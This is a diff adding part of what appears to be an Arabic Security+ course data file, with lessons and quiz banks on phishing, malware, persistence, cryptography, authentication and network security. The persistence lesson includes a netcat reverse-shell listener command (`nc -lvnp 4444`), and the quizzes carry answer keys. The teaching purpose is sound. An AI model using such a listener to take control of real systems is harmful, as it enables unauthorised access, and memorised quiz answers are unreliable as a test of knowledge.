+{t:'ord',q:'رتّب مراحل اختبار الاختراق:',o:['التخطيط والإذن','الاستطلاع','الفحص','الاستغلال','ما بعد الاستغلال','التقرير'],e:'التقرير هو المنتج النهائي الذي يدفع العميل ثمنه.'},
+['الانتقال من جهاز مخترق إلى أجهزة أخرى في نفس الشبكة يسمى:',['Phishing','Lateral movement','Footprinting','Fuzzing'],1,'الحركة الجانبية.'],
+{sc:1,q:'الماسح أبلغ عن ثغرة حرجة في Apache على خادم، وعند التحقق وجدت أن الخادم يستخدم Nginx أصلاً. ما هذا؟',o:['False negative','False positive','True positive'],a:1,e:'إنذار عن ثغرة غير موجودة.'},
+['ما الوثيقة التي تحدد ما يُسمح للمختبر بفعله ومتى؟',['Rules of Engagement','CVE','IoC','SLA'],0,'قواعد الاشتباك + النطاق.']
+]},
+
+{id:'se-malware',t:'الهندسة الاجتماعية والبرمجيات الخبيثة',sub:'أساليب خداع البشر، أنواع التصيد، مبادئ الإقناع، عائلات البرمجيات الخبيثة ومؤشراتها، الأبواب الخلفية.',vids:V('secplus',[11,13],'Security+ الحلقة'),
+pages:[
+{h:'لماذا يخدعون الإنسان؟',b:`<p>اختراق إنسان أسهل من اختراق جدار ناري. <b>الهندسة الاجتماعية<\/b> تستغل مشاعرنا: الخوف، العجلة، الثقة، الفضول، الطمع.<\/p>
+${cmp(['المبدأ','كيف يُستغل'],[['السلطة Authority','"أنا المدير، نفّذ فوراً"'],['الإلحاح Urgency','"حسابك سيُغلق خلال ساعة"'],['الندرة Scarcity','"العرض لأول 10 أشخاص فقط"'],['الإجماع Social proof','"كل زملائك ثبّتوا هذا البرنامج"'],['الألفة Familiarity','التظاهر بأنه صديق أو زميل'],['الترهيب Intimidation','التهديد بعقوبة']])}`},
+{h:'عائلة التصيد',b:`${cmp(['النوع','القناة','الهدف'],[['Phishing','بريد جماعي','أي أحد'],['Spear phishing','بريد مخصص','شخص أو قسم محدد باسمه'],['Whaling','بريد مخصص','المدراء الكبار'],['Vishing','مكالمة هاتفية','أي أحد، مثل "الدعم الفني"'],['Smishing','رسالة SMS','رابط "طردك متأخر"'],['BEC','بريد مدير مزوّر','تحويل أموال للمحتال']])}
+<p>أساليب أخرى: <b>Pretexting<\/b> قصة مختلقة مقنعة، <b>Watering hole<\/b> اختراق موقع يزوره الضحايا عادة، <b>Typosquatting<\/b> نطاق شبيه مثل <code>paypa1.com<\/code>، <b>Baiting<\/b> ترك فلاشة مغرية، و<b>Dumpster diving<\/b> البحث في النفايات.<\/p>
+${tip('جرّب لعبة "صيد الرسائل" في تبويب التدريب لتتمرن على كشف رسائل التصيد الحقيقية.')}`,q:['رسالة SMS تقول إن طردك محتجز مع رابط للدفع. ما اسم الهجوم؟',['Vishing','Smishing','Whaling'],1,'SMS + Phishing.']},
+{h:'عائلات البرمجيات الخبيثة بالتفصيل',b:`${cmp(['النوع','السلوك','مؤشر يكشفه'],[['Ransomware','يشفّر الملفات ويطلب فدية','امتدادات غريبة وملف تعليمات الدفع'],['Trojan / RAT','يمنح المهاجم تحكماً عن بعد','اتصال دائم بخادم مجهول'],['Worm','ينتشر ذاتياً','حركة شبكة كبيرة مفاجئة'],['Rootkit','يخفي نفسه في النواة','أدوات النظام تكذب؛ يحتاج فحصاً من خارج النظام'],['Keylogger','يسجل ضغطات المفاتيح','عملية مجهولة تقرأ لوحة المفاتيح'],['Logic bomb','ينفجر عند شرط معين','كود مخفي ينتظر تاريخاً أو حدثاً'],['Fileless malware','يعيش في الذاكرة و PowerShell','لا ملفات على القرص؛ يكشفه تحليل الذاكرة'],['Botnet','شبكة أجهزة مخترقة تُدار مركزياً','اتصالات C2 منتظمة']])}
+<p><b>C2 (Command and Control):<\/b> الخادم الذي يرسل منه المهاجم الأوامر لأجهزة الضحايا.<\/p>`},
+{h:'الأبواب الخلفية والاستمرارية',b:`<p>بعد الاختراق، يريد المهاجم أن يبقى. أشهر طرق <b>الاستمرارية (Persistence)<\/b>:<\/p>
+<ul><li>مفاتيح <b>Run<\/b> في السجل ومجلد Startup.<\/li><li><b>المهام المجدولة<\/b> Scheduled Tasks و <b>cron<\/b> في لينكس.<\/li><li>تثبيت <b>خدمة<\/b> جديدة تعمل مع النظام.<\/li><li>إنشاء <b>حساب مستخدم<\/b> مخفي.<\/li><li><b>Web shell<\/b>: ملف صغير على خادم الويب ينفذ الأوامر.<\/li><\/ul>
+<p>في مختبر Security+ تُنشأ "Backdoor" باستخدام <b>netcat<\/b> مثلاً: <code dir="ltr">nc -lvnp 4444<\/code> لاستقبال اتصال عكسي Reverse shell.<\/p>
+${note('المدافع يبحث عن هذه الأماكن نفسها أثناء التحقيق: Autoruns من Sysinternals يعرض كل ما يعمل تلقائياً في ويندوز.')}`,q:['أداة Sysinternals التي تعرض كل البرامج التي تعمل تلقائياً مع الإقلاع؟',['Autoruns','Wireshark','Nmap'],0,'تكشف أماكن الاستمرارية.']}
+],
+bank:[
+['بريد مخصص باسمك ووظيفتك يطلب ملفاً سرياً من "مديرك". ما النوع؟',['Phishing عام','Spear phishing','Smishing','DDoS'],1,'مستهدف ومخصص.'],
+['التصيد الموجّه لكبار المدراء يسمى:',['Whaling','Vishing','Pharming'],0,'صيد "الحيتان".'],
+['مكالمة من "الدعم الفني" تطلب رمز التحقق الذي وصلك:',['Vishing','Smishing','Baiting'],0,'Voice phishing.'],
+['تسجيل نطاق micros0ft.com لخداع المستخدمين:',['Typosquatting','Tailgating','Spoofing ARP'],0,'نطاق يشبه الأصلي بخطأ إملائي.'],
+['"الحساب سيُغلق خلال 30 دقيقة إن لم تؤكد بياناتك" يستغل مبدأ:',['الندرة','الإلحاح Urgency','الإجماع'],1,'الضغط بالوقت يمنع التفكير.'],
+['برمجية تشفّر الملفات وتطلب عملة رقمية:',['Spyware','Ransomware','Adware','Worm'],1,'فدية.'],
+['برمجية خبيثة لا تكتب أي ملف على القرص وتعمل من الذاكرة وأدوات النظام:',['Fileless malware','Boot sector virus','Macro virus'],0,'تسمى أيضاً Living off the Land.'],
+{t:'in',q:'ما اختصار الخادم الذي يتحكم منه المهاجم بالأجهزة المصابة؟',a:['c2','c&c','cnc'],ph:'حرف ورقم',e:'Command and Control.'},
+{t:'tf',q:'كود يضعه مبرمج ليحذف قاعدة البيانات إذا حُذف اسمه من كشف الرواتب يسمى Logic bomb.',a:true,e:'ينفذ عند تحقق شرط.'},
+['أي طريقة استمرارية خاصة بخوادم الويب؟',['Web shell','Keylogger','Phishing'],0,'ملف ينفذ الأوامر عبر المتصفح.'],
+{sc:1,q:'عشرات الأجهزة في الشركة تتصل كل 60 ثانية بالعنوان نفسه في دولة أخرى عبر HTTPS. ما الاستنتاج الأرجح؟',o:['تحديثات عادية لويندوز','أجهزة مصابة تتصل بخادم C2 (Beaconing)','عطل في الراوتر'],a:1,e:'الاتصال المنتظم Beaconing علامة كلاسيكية على Botnet.'},
+['ترك فلاشات مكتوب عليها "رواتب 2026" في موقف الشركة:',['Baiting','Whaling','Pretexting'],0,'الطُّعم يستغل الفضول.'],
+['ما الذي يجعل Rootkit صعب الكشف؟',['حجمه كبير','يعدّل النظام ليخفي ملفاته وعملياته','يعمل فقط في الليل'],1,'يُكشف غالباً بالإقلاع من وسط خارجي أو تحليل الذاكرة.']
+]},
+
+{id:'crypto',t:'التشفير والبنية التحتية للمفتاح العام PKI',sub:'المتماثل وغير المتماثل، الهاش والملح، التوقيع الرقمي، الشهادات وسلسلة الثقة، دورة حياة الشهادة.',vids:V('secplus',[14,16],'Security+ الحلقة'),
+pages:[
+{h:'المفردات الأساسية',b:`<ul><li><b>النص الواضح Plaintext<\/b> ← خوارزمية + مفتاح ← <b>النص المشفّر Ciphertext<\/b>.<\/li><li><b>الخوارزمية<\/b> معروفة للجميع، و<b>السر كله في المفتاح<\/b> (مبدأ كيركهوفس).<\/li><li><b>طول المفتاح<\/b> بالبت: كل بت إضافي يضاعف عدد الاحتمالات. AES-256 فيه 2<sup>256<\/sup> مفتاحاً محتملاً.<\/li><\/ul>
+${flow(['Plaintext','تشفير + مفتاح','Ciphertext','فك + مفتاح','Plaintext'],2)}`},
+{h:'المتماثل مقابل غير المتماثل',b:`${cmp(['','المتماثل Symmetric','غير المتماثل Asymmetric'],[['المفاتيح','مفتاح واحد مشترك','زوج: عام Public وخاص Private'],['السرعة','سريع جداً','بطيء'],['المشكلة','كيف أوصل المفتاح للطرف الآخر بأمان؟','لا يصلح لتشفير بيانات ضخمة'],['أمثلة','AES، ChaCha20 (و DES/3DES قديمة)','RSA، ECC، Diffie-Hellman']])}
+<p><b>الحل الذكي (التشفير الهجين):<\/b> هكذا يعمل HTTPS: يستخدم غير المتماثل لتبادل <b>مفتاح جلسة<\/b> بأمان، ثم يشفّر كل البيانات بالمتماثل السريع.<\/p>
+${tip('القاعدة الذهبية: ما يُشفَّر بالمفتاح <b>العام<\/b> لا يفكه إلا <b>الخاص<\/b> (سرية). وما يُوقَّع بالمفتاح <b>الخاص<\/b> يتحقق منه أي أحد بالمفتاح <b>العام<\/b> (توقيع).')}`,q:['أحمد يريد إرسال رسالة سرية لسارة. بأي مفتاح يشفّرها؟',['المفتاح الخاص لأحمد','المفتاح العام لسارة','المفتاح العام لأحمد'],1,'فلا يفكها إلا مفتاح سارة الخاص.']},
+{h:'الهاش والملح',b:`<p><b>دالة الهاش<\/b> تحول أي مدخل إلى بصمة ثابتة الطول، باتجاه واحد. تغيير حرف واحد يغيّر البصمة كلياً (تأثير الانهيار).<\/p>
+<pre dir="ltr"><code>SHA256("hello")  = 2cf24dba5fb0a30e...
+SHA256("hello!") = ce06092fb948d9ff...<\/code><\/pre>
+${cmp(['الخوارزمية','الحالة'],[['MD5','مكسورة (تصادمات)؛ للتحقق السريع فقط'],['SHA-1','مكسورة عملياً'],['SHA-256 / SHA-3','آمنة'],['bcrypt / Argon2','مصممة لكلمات المرور: بطيئة عمداً']])}
+<p><b>الملح Salt:<\/b> قيمة عشوائية تضاف لكل كلمة مرور قبل الهاش، فيصبح لشخصين بنفس كلمة المرور هاش مختلف، وتفشل جداول قوس قزح <b>Rainbow tables<\/b> المحسوبة مسبقاً.<\/p>`,q:['ما فائدة الملح Salt في تخزين كلمات المرور؟',['يجعل الهاش أقصر','يجعل الجداول المحسوبة مسبقاً بلا فائدة','يشفّر قاعدة البيانات'],1,'كل مستخدم له ملح مختلف.']},
+{h:'التوقيع الرقمي',b:`${dg(SVG_SIGN,'كيف يُصنع التوقيع الرقمي ويُتحقق منه')}
+<p>التوقيع الرقمي يحقق ثلاثة أمور: <b>السلامة<\/b> (لم تتغير الرسالة)، <b>المصادقة<\/b> (من المرسل)، و<b>عدم الإنكار Non-repudiation<\/b> (لا يستطيع المرسل أن ينكر لأنه وحده يملك مفتاحه الخاص).<\/p>`,q:['أي مفتاح يستخدمه المرسل لإنشاء التوقيع الرقمي؟',['العام','الخاص','مفتاح الجلسة'],1,'والمستقبل يتحقق بالعام.']},
+{h:'الشهادات وسلسلة الثقة',b:`<p>كيف تعرف أن المفتاح العام لموقع البنك يخص البنك فعلاً؟ عبر <b>شهادة رقمية X.509<\/b> توقّعها <b>سلطة شهادات CA<\/b> موثوقة.<\/p>
+${flow(['Root CA (في متصفحك)','Intermediate CA','شهادة الموقع bank.com'],0)}
+<p>الشهادة تحتوي: اسم النطاق، المفتاح العام، تاريخ الصلاحية، الجهة المُصدرة، وتوقيعها.<\/p>
+${cmp(['المصطلح','المعنى'],[['CSR','طلب توقيع شهادة ترسله للـ CA مع مفتاحك العام'],['CRL / OCSP','طرق التحقق من أن الشهادة لم تُلغَ'],['Wildcard','شهادة لكل النطاقات الفرعية *.example.com'],['Self-signed','موقّعة ذاتياً؛ المتصفح يحذّر منها'],['Certificate pinning','التطبيق يقبل شهادة محددة فقط']])}
+${fig('hsm','وحدة أمن عتادية HSM: تحفظ المفاتيح الخاصة لسلطات الشهادات والبنوك')}`},
+{h:'دورة حياة الشهادة',b:`${cycle(['توليد زوج المفاتيح','إنشاء CSR','تحقق CA وإصدار الشهادة','التثبيت والاستخدام','التجديد قبل الانتهاء','الإلغاء Revocation عند تسرب المفتاح'])}
+<p>شهادة منتهية الصلاحية توقف موقعاً كاملاً عن العمل، ولهذا تعتمد المواقع على التجديد التلقائي مثل <b>Let's Encrypt<\/b>. وإذا سُرق المفتاح الخاص يجب <b>إلغاء<\/b> الشهادة فوراً لتظهر في قوائم CRL و OCSP.<\/p>`,q:['سُرق المفتاح الخاص لشهادة موقعك. ما الإجراء الأول؟',['انتظار انتهاء الصلاحية','إلغاء الشهادة وإصدار أخرى بمفتاح جديد','تغيير كلمة مرور لوحة التحكم'],1,'الإلغاء يمنع انتحال موقعك.']}
+],
+bank:[
+['أي خوارزمية متماثلة؟',['RSA','AES','ECC','Diffie-Hellman'],1,'AES مفتاح واحد للتشفير والفك.'],
+['المشكلة الأساسية في التشفير المتماثل:',['البطء','توزيع المفتاح بأمان','لا يمكن فكه'],1,'يُحل بتبادل المفاتيح غير المتماثل.'],
+['HTTPS يستخدم:',['المتماثل فقط','غير المتماثل فقط','الاثنين معاً (هجين)'],2,'غير متماثل للمصافحة، ومتماثل للبيانات.'],
+{t:'tf',q:'يمكن عكس هاش SHA-256 رياضياً للحصول على النص الأصلي.',a:false,e:'باتجاه واحد؛ "الكسر" يكون بالتخمين والمقارنة فقط.'},
+['أي دالة هاش لم تعد آمنة؟',['SHA-256','MD5','SHA-3','Argon2'],1,'MD5 فيه تصادمات معروفة.'],
+['خوارزمية مصممة لتخزين كلمات المرور وبطيئة عمداً:',['MD5','bcrypt','AES','Base64'],1,'البطء يجعل التخمين مكلفاً.'],
+['ما الذي يثبت أن الشهادة لم تُلغَ قبل انتهائها؟',['CSR','OCSP أو CRL','Wildcard','Salt'],1,'استعلام حالة الإلغاء.'],
+{t:'in',q:'ما اختصار الطلب الذي ترسله لسلطة الشهادات لتصدر لك شهادة؟',a:['csr'],ph:'3 أحرف',e:'Certificate Signing Request.'},
+['التوقيع الرقمي يحقق كل ما يلي عدا:',['السلامة','عدم الإنكار','السرية','المصادقة'],2,'التوقيع لا يخفي محتوى الرسالة.'],
+['أين تُحفظ شهادات Root CA الموثوقة على جهازك؟',['في مخزن الشهادات في المتصفح/النظام','في الراوتر','في ملف hosts'],0,'Trust store.'],
+['شهادة واحدة تغطي mail.site.com و shop.site.com و www.site.com:',['Self-signed','Wildcard *.site.com','Root'],1,'النجمة تغطي النطاقات الفرعية.'],
+{t:'ord',q:'رتّب خطوات الحصول على شهادة لموقعك:',o:['توليد زوج المفاتيح','إنشاء CSR','تحقق CA من ملكية النطاق','إصدار الشهادة','تثبيتها على الخادم'],e:'المفتاح الخاص لا يغادر خادمك أبداً.'},
+{sc:1,q:'مهاجم سرق قاعدة بيانات فيها هاش كلمات مرور بـ MD5 بدون ملح. ما الذي يجعل هذا كارثياً؟',o:['MD5 سريع جداً وجداول قوس قزح تكسر الكلمات الشائعة فوراً','لا شيء، الهاش لا يُكسر','لأن MD5 تشفير متماثل'],a:0,e:'الحل: Argon2/bcrypt مع ملح فريد.'},
+['جهاز عتادي مخصص لحفظ المفاتيح الخاصة وتنفيذ عمليات التشفير بأمان:',['HSM','NIC','UPS','KVM'],0,'Hardware Security Module.']
+]},
+
+{id:'iam',t:'الهوية والمصادقة وإدارة الحسابات',sub:'عوامل المصادقة، هجمات كلمات المرور، المصادقة المركزية Kerberos و RADIUS، SSO والاتحاد، نماذج التحكم بالوصول، التدقيق.',vids:V('secplus',[17,23],'Security+ الحلقة'),
+pages:[
+{h:'IAAA: أربع خطوات للوصول',b:`${flow(['التعريف Identification','المصادقة Authentication','التفويض Authorization','المحاسبة Accounting'],1)}
+<ul><li><b>التعريف:<\/b> أنا "ahmed" (اسم المستخدم).<\/li><li><b>المصادقة:<\/b> أثبت ذلك (كلمة مرور، بصمة).<\/li><li><b>التفويض:<\/b> مسموح لك بقراءة ملفات المحاسبة فقط.<\/li><li><b>المحاسبة:<\/b> سجل بكل ما فعلته ومتى.<\/li><\/ul>`},
+{h:'عوامل المصادقة',b:`${cmp(['العامل','أمثلة'],[['شيء تعرفه Something you know','كلمة مرور، PIN، سؤال أمان'],['شيء تملكه Something you have','هاتف بتطبيق OTP، مفتاح أمان، بطاقة ذكية'],['شيء أنت عليه Something you are','بصمة، وجه، قزحية'],['شيء تفعله Something you do','طريقة الكتابة أو المشي'],['مكانك Somewhere you are','الموقع الجغرافي أو الشبكة']])}
+${figs(['smartcard','بطاقة ذكية فيها شريحة'],['token','مفتاح أمان مادي'],['finger','قارئ بصمة'])}
+${warn('كلمة مرور + سؤال أمان = عاملان من <b>نفس النوع<\/b> (شيء تعرفه)، فهذه ليست MFA حقيقية.')}
+<p>في البيومترية مقياسان: <b>FAR<\/b> قبول شخص خاطئ (خطر أمني)، و<b>FRR<\/b> رفض الشخص الصحيح (إزعاج). نقطة تساويهما <b>CER<\/b>.<\/p>`,q:['أي مزيج يعتبر مصادقة متعددة العوامل فعلاً؟',['كلمة مرور + PIN','كلمة مرور + رمز من تطبيق على الهاتف','بصمة + بصمة إصبع آخر'],1,'شيء تعرفه + شيء تملكه.']},
+{h:'هجمات كلمات المرور',b:`${cmp(['الهجوم','الفكرة'],[['Brute force','تجربة كل الاحتمالات'],['Dictionary','تجربة كلمات من قائمة شائعة مثل rockyou.txt'],['Password spraying','كلمة شائعة واحدة (Winter2026!) على آلاف الحسابات لتجنب القفل'],['Credential stuffing','تجربة كلمات مسربة من موقع آخر'],['Rainbow table','جداول هاش محسوبة مسبقاً'],['Pass-the-hash','استخدام الهاش نفسه للدخول دون معرفة الكلمة']])}
+<p>في مختبر Security+ تُكسر الهاشات بأدوات مثل <b>John the Ripper<\/b> و<b>Hashcat<\/b> لتفهم لماذا الكلمات القصيرة خطيرة. جرّب أيضاً "مختبر كلمات المرور" في تبويب التدريب.<\/p>`,q:['مهاجم يجرب كلمة Summer2026 على 5000 حساب، محاولة واحدة لكل حساب. ما اسم الهجوم؟',['Brute force','Password spraying','Rainbow table'],1,'يتجنب سياسة القفل بمحاولة واحدة لكل حساب.']},
+{h:'المصادقة المركزية: Kerberos و RADIUS و LDAP',b:`<p>في الشركات لا يُحفظ حسابك في كل جهاز، بل في خادم مركزي.<\/p>
+<p><b>Kerberos<\/b> (في Active Directory) يعمل بالتذاكر:<\/p>
+${steps(['تسجل الدخول فيعطيك مركز توزيع المفاتيح KDC تذكرة <b>TGT<\/b> (تذكرة منح التذاكر).','عندما تريد خدمة (مجلد مشترك مثلاً) تقدم TGT وتطلب <b>تذكرة خدمة<\/b>.','تقدم تذكرة الخدمة للخادم فيسمح لك، دون أن تنتقل كلمة مرورك عبر الشبكة.'])}
+${cmp(['البروتوكول','الاستخدام'],[['LDAP / LDAPS (389 / 636)','الاستعلام عن الدليل: المستخدمون والمجموعات'],['RADIUS','مصادقة الشبكة: Wi-Fi الشركات و VPN'],['TACACS+','إدارة أجهزة الشبكة، يشفّر الحزمة كاملة'],['802.1X','لا يدخل جهاز الشبكة حتى يُصادَق عليه']])}
+${warn('Kerberos حساس للوقت: إذا اختلفت ساعة الجهاز عن الخادم بأكثر من 5 دقائق تفشل المصادقة. ولهذا NTP مهم أمنياً.')}`,q:['ما اسم التذكرة الأولى التي يمنحها Kerberos بعد تسجيل الدخول؟',['TGT','CSR','OTP'],0,'Ticket Granting Ticket.']},
+{h:'SSO والاتحاد',b:`<p><b>الدخول الموحد SSO:<\/b> تسجل دخولك مرة واحدة وتصل لكل التطبيقات. مريح، لكن الحساب يصبح "مفتاحاً رئيسياً" فيجب حمايته بـ MFA.<\/p>
+${cmp(['المعيار','الاستخدام'],[['SAML','SSO لتطبيقات المؤسسات عبر XML'],['OAuth 2.0','تفويض: "اسمح لهذا التطبيق بقراءة صوري" دون إعطائه كلمة المرور'],['OpenID Connect','طبقة هوية فوق OAuth: "الدخول بحساب Google"']])}
+<p><b>الاتحاد Federation:<\/b> شركتان تثقان بهويات بعضهما، فيدخل موظف الشركة A إلى خدمات الشركة B بحسابه نفسه.<\/p>`},
+{h:'نماذج التحكم بالوصول وإدارة الحسابات',b:`${cmp(['النموذج','من يقرر','مثال'],[['DAC تقديري','مالك الملف','صلاحيات NTFS ولينكس العادية'],['MAC إلزامي','النظام حسب تصنيف السرية','سري، سري للغاية (الجيوش)، و SELinux'],['RBAC حسب الدور','الدور الوظيفي','كل "محاسب" له صلاحيات المحاسبين'],['ABAC حسب الخصائص','قواعد على خصائص متعددة','"مسموح للطبيب، في الدوام، من جهاز الشركة"'],['Rule-based','قواعد عامة','جدار ناري، ساعات الدخول']])}
+<h3>دورة حياة الحساب<\/h3><ul><li><b>Onboarding:<\/b> إنشاء الحساب بأقل الصلاحيات.<\/li><li><b>مراجعات دورية<\/b> للصلاحيات لمنع تراكمها (Privilege creep).<\/li><li><b>Offboarding:<\/b> تعطيل الحساب فور مغادرة الموظف.<\/li><li><b>فصل المهام Separation of duties<\/b> و<b>التدوير الوظيفي Job rotation<\/b> و<b>الإجازة الإلزامية<\/b> لكشف الاحتيال.<\/li><li><b>إدارة الحسابات المميزة PAM<\/b> للحسابات الحساسة.<\/li><\/ul>`,q:['موظف انتقل بين 4 أقسام خلال سنوات واحتفظ بصلاحيات كل قسم. ما اسم المشكلة؟',['Privilege creep','Phishing','Federation'],0,'تراكم الصلاحيات، ويُعالج بالمراجعات الدورية.']},
+{h:'التدقيق وسياسات التدقيق',b:`<p>لا فائدة من الصلاحيات دون <b>سجلات<\/b> تخبرك من فعل ماذا. في ويندوز تُفعَّل <b>Audit policies<\/b> عبر Group Policy لتسجيل: الدخول والخروج، الوصول للملفات الحساسة، تغيير الصلاحيات، إنشاء الحسابات.<\/p>
+<p>وفي لينكس: <code>/var/log/auth.log<\/code> لمحاولات الدخول، و<code>sudo<\/code> يسجل كل أمر بصلاحيات root. الصلاحيات تُدار بـ <code>chmod<\/code> و<code>chown<\/code> و<code>usermod<\/code>.<\/p>
+${tip('سجلات مركزية + مراجعة منتظمة = تكتشف الحساب المخترق قبل أن يصبح كارثة. هذا عمل محلل SOC اليومي.')}`}
+],
+bank:[
+['كلمة مرور + رمز SMS هما:',['عامل واحد','عاملان: شيء تعرفه وشيء تملكه','ثلاثة عوامل'],1,'معرفة + امتلاك.'],
+['البصمة مثال على:',['Something you know','Something you have','Something you are'],2,'بيومترية.'],
+['أي مقياس بيومتري هو الأخطر أمنياً إذا ارتفع؟',['FRR','FAR','CER'],1,'قبول شخص غير مصرح.'],
+['تجربة كلمات مرور مسربة من موقع ألعاب على حسابات بنكية:',['Credential stuffing','Spraying','Rainbow'],0,'يعتمد على إعادة استخدام كلمات المرور.'],
+{t:'tf',q:'Kerberos يرسل كلمة مرور المستخدم إلى كل خادم يطلب الوصول إليه.',a:false,e:'يعمل بالتذاكر وتبقى الكلمة محلية.'},
+['أي بروتوكول يُستخدم عادة لمصادقة شبكة Wi-Fi المؤسسات و VPN؟',['RADIUS','FTP','SMTP'],0,'غالباً مع 802.1X.'],
+['زر "الدخول بحساب Google" يعتمد غالباً على:',['OpenID Connect فوق OAuth 2.0','Telnet','Kerberos','SNMP'],0,'OIDC للهوية.'],
+['نموذج التحكم الذي يمنح الصلاحيات حسب المسمى الوظيفي:',['DAC','MAC','RBAC','ABAC'],2,'Role-Based.'],
+['نموذج يعتمد على تصنيفات سرية يحددها النظام لا المالك:',['MAC','DAC','RBAC'],0,'Mandatory.'],
+{t:'in',q:'ما المنفذ الافتراضي لـ LDAPS المشفّر؟',a:['636'],ph:'رقم',e:'LDAP على 389 و LDAPS على 636.'},
+['ما أهم إجراء عند مغادرة موظف للشركة؟',['إرسال هدية','تعطيل حساباته فوراً واسترجاع أجهزته','ترك الحساب للرجوع إليه'],1,'الحسابات اليتيمة باب خلفي جاهز.'],
+['منع شخص واحد من إنشاء المورد والموافقة على الدفع له معاً:',['Job rotation','Separation of duties','SSO'],1,'فصل المهام يمنع الاحتيال المنفرد.'],
+{t:'ord',q:'رتّب خطوات الوصول IAAA:',o:['Identification','Authentication','Authorization','Accounting'],e:'من أنت؟ أثبت. ماذا يحق لك؟ ماذا فعلت؟'},
+{sc:1,q:'سجلات الدخول تظهر محاولة فاشلة واحدة على 3000 حساب مختلف خلال ساعة، كلها بنفس كلمة المرور. ما الدفاع الأنسب؟',o:['زيادة حد قفل الحساب','MFA وحظر كلمات المرور الشائعة ومراقبة المصدر','إيقاف السجلات'],a:1,e:'هذا Password spraying، والقفل لا يكشفه.'},
+['لماذا يجب مزامنة الوقت NTP في بيئة Active Directory؟',['لتظهر الساعة صحيحة فقط','لأن Kerberos يرفض التذاكر إذا اختلف الوقت كثيراً','لتسريع الإنترنت'],1,'فرق أكثر من 5 دقائق افتراضياً.']
+]},
+
+{id:'netsec',t:'تصميم الشبكات الآمنة وأجهزتها وبروتوكولاتها',sub:'التقسيم و DMZ و VLAN و Zero Trust، الجدران النارية و IDS/IPS والوكيل، VPN، البروتوكولات الآمنة، SSH.',vids:V('secplus',[24,33],'Security+ الحلقة'),
+pages:[
+{h:'لا تضع كل شيء في غرفة واحدة',b:`<p><b>التقسيم Segmentation<\/b> يعني تقسيم الشبكة إلى مناطق، فإذا اخترقت منطقة لا يصل المهاجم للبقية بسهولة.<\/p>
+${dg(SVG_DMZ,'المنطقة المعزولة DMZ بين جدارين ناريين: إذا اختُرق الخادم العام يبقى جدار ثانٍ يحمي الشبكة الداخلية')}
+<ul><li><b>DMZ:<\/b> للخوادم التي يجب أن يصلها الناس من الإنترنت (موقع الويب، البريد).<\/li><li><b>VLAN:<\/b> تقسيم منطقي على نفس السويتش: شبكة للموظفين، أخرى للكاميرات، أخرى للضيوف.<\/li><li><b>Air gap:<\/b> شبكة مفصولة تماماً عن أي شيء آخر (أنظمة التحكم الصناعي الحساسة).<\/li><li><b>Zero Trust:<\/b> "لا تثق بأحد، تحقق دائماً"، حتى من داخل الشبكة.<\/li><\/ul>`},
+{h:'الجدران النارية',b:`${cmp(['النوع','ماذا يفحص'],[['Packet filter','IP والمنفذ والبروتوكول فقط، لكل حزمة وحدها'],['Stateful','يتذكر الاتصالات، فيسمح بالرد على اتصال بدأته أنت'],['NGFW الجيل التالي','يفهم التطبيقات (يميز Facebook عن الويب العادي) ويدمج IPS'],['WAF','جدار مخصص لتطبيقات الويب، يوقف SQLi و XSS']])}
+<p>القواعد تُقرأ من الأعلى للأسفل، وأول قاعدة تطابق تُطبّق. وفي النهاية دائماً: <b>Implicit deny<\/b> أي رفض كل ما لم يُسمح به صراحة.<\/p>
+<pre dir="ltr"><code>1  ALLOW  TCP  any       -> 10.0.1.10  443
+2  ALLOW  TCP  10.0.2.0/24 -> 10.0.1.20 22
+3  DENY   ANY  any       -> any<\/code><\/pre>`,q:['ما المقصود بـ Implicit deny؟',['السماح بكل شيء','رفض كل ما لم تسمح به قاعدة صريحة','حذف القواعد القديمة'],1,'القاعدة الأخيرة الضمنية.']},
+{h:'IDS و IPS والوكيل وموازن الأحمال',b:`${cmp(['الجهاز','الوظيفة'],[['IDS','يكشف وينبّه فقط (مثل جهاز الإنذار)'],['IPS','يكشف ويمنع فوراً (يقف في طريق الحركة)'],['Proxy','وسيط يرسل الطلبات نيابة عنك، يفلتر المواقع ويخفي العناوين الداخلية'],['Load balancer','يوزع الطلبات على عدة خوادم للتوافر'],['NAC','يفحص الجهاز قبل السماح له بدخول الشبكة'],['SIEM','يجمع السجلات من كل الأجهزة ويربطها ليكشف الهجمات']])}
+<p>طريقة الكشف: <b>بالتوقيع Signature<\/b> (يعرف الهجمات المعروفة فقط) أو <b>بالشذوذ Anomaly<\/b> (يعرف السلوك الطبيعي وينبّه على المختلف، فيكشف الجديد لكن بإنذارات كاذبة أكثر). في مختبر Security+ يُستخدم <b>Snort<\/b> و <b>Suricata<\/b>.<\/p>`,q:['جهاز يكشف الهجوم ويقطعه تلقائياً:',['IDS','IPS','Proxy'],1,'Prevention.']},
+{h:'البروتوكولات الآمنة',b:`${cmp(['غير آمن','بديله الآمن','المنفذ الآمن'],[['HTTP','HTTPS (TLS)','443'],['Telnet','SSH','22'],['FTP','SFTP (عبر SSH) أو FTPS','22 / 990'],['SNMPv1/v2','SNMPv3','161'],['LDAP','LDAPS','636'],['DNS العادي','DNSSEC (توقيع) و DoH (تشفير)','53 / 443'],['POP3 / IMAP','POP3S / IMAPS','995 / 993'],['NTP','NTS','123']])}
+<p><b>DNSSEC<\/b> يوقّع سجلات DNS فيمنع تسميم الذاكرة المؤقتة DNS poisoning الذي يرسلك لموقع مزيف.<\/p>`,q:['البديل الآمن لـ SNMP v2 لإدارة أجهزة الشبكة:',['SNMPv3','SNMPv1','Telnet'],0,'v3 يدعم المصادقة والتشفير.']},
+{h:'الشبكات الافتراضية الخاصة VPN',b:`<p><b>VPN<\/b> ينشئ نفقاً مشفراً عبر شبكة غير موثوقة كالإنترنت.<\/p>
+${cmp(['النوع','الاستخدام'],[['Site-to-site','يربط فرعين للشركة بشكل دائم'],['Remote access','موظف من بيته إلى شبكة الشركة'],['Full tunnel','كل حركتك تمر عبر الشركة'],['Split tunnel','حركة الشركة فقط تمر بالنفق، والباقي مباشرة']])}
+<p>بروتوكولات: <b>IPsec<\/b> (بوضعين Transport و Tunnel، ومكونين AH للسلامة و ESP للتشفير)، و<b>SSL/TLS VPN<\/b> مثل OpenVPN، و<b>WireGuard<\/b> الحديث.<\/p>`},
+{h:'خادم SSH آمن',b:`<p>في مختبر Security+ تُضبط خوادم SSH. أفضل الممارسات:<\/p>
+<pre dir="ltr"><code># /etc/ssh/sshd_config
+PermitRootLogin no
+PasswordAuthentication no      # المفاتيح فقط
+PubkeyAuthentication yes
+AllowUsers admin
+MaxAuthTries 3<\/code><\/pre>
